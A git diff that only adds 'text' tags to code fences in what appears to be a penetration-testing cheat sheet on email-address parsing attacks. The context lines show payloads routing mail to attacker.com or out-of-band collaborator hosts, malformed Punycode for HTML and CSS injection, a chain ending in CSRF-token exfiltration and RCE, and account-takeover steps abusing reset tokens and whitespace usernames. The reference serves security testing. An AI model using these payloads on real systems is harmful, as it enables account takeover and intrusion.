@@ -173,14 +173,14 @@ spoofing, access control bypass, and sometimes RCE.
 
 ### UUCP Bang-Path (Sendmail)
 
-```
+```text
 UNIQUE-ID.oast.pro!collab\@target.example.com
 # Sendmail interprets as going to UNIQUE-ID.oast.pro, not target.example.com
 ```
 
 ### Source Route Percent-Hack (Postfix)
 
-```
+```text
 collab%attacker.com(@target.example.com
 # Postfix sends to attacker.com via percent-hack
 ```
@@ -192,7 +192,7 @@ Email headers support encoded-word format: `=?charset?encoding?data?=`
 Attack: inject `@`, `>`, and null bytes via encoded-word to split email at SMTP
 layer:
 
-```
+```text
 # Probe for encoded-word parsing:
 =?utf-8?q?=41=42=43collab?=@target.example.com
 # If oast.pro receives SMTP with "ABCcollab@...", encoded-word is parsed
@@ -218,7 +218,7 @@ String.fromCodePoint(0x2740)         // ❀ → @ (0x2740 % 256 = 0x40)
 
 ### Malformed Punycode → HTML Injection
 
-```
+```text
 xn--0049     → ,
 xn--0117     → @
 xn--svg/-9x6 → <svg/
@@ -226,7 +226,7 @@ xn--svg/-9x6 → <svg/
 
 Attack chain (Punycode → CSS injection → CSRF → RCE):
 
-```
+```text
 1. Register with: foo@xn--style-d0c...  → stored as foo@<style...
 2. Register second account w/ CSS exfiltration payload in name
 3. Admin visits user list → CSS loads → CSRF token exfiltrated
@@ -294,7 +294,7 @@ normalizing email addresses treats these as distinct accounts.
 
 **Combined: Token Not Invalidated After Email Change:**
 
-```
+```text
 1. Register w/ throwaway email: attacker_temp@mail.com
 2. Request password reset → token T1 sent to attacker_temp@mail.com
 3. Change account email to victim@target.example.com (before using T1)
@@ -309,7 +309,7 @@ normalizing email addresses treats these as distinct accounts.
 Apps trimming whitespace during password reset but not during registration →
 collide w/ existing usernames.
 
-```
+```text
 1. Register username "admin " (trailing space) — accepted at registration
 2. Request password reset for "admin " — app trims → looks up "admin"
 3. Reset token sent to attacker's email for admin's account
@@ -317,7 +317,7 @@ collide w/ existing usernames.
 
 **Whitespace variants to test:**
 
-```
+```text
 "admin "      # trailing ASCII space
 " admin"      # leading space
 "admin\t"     # trailing tab
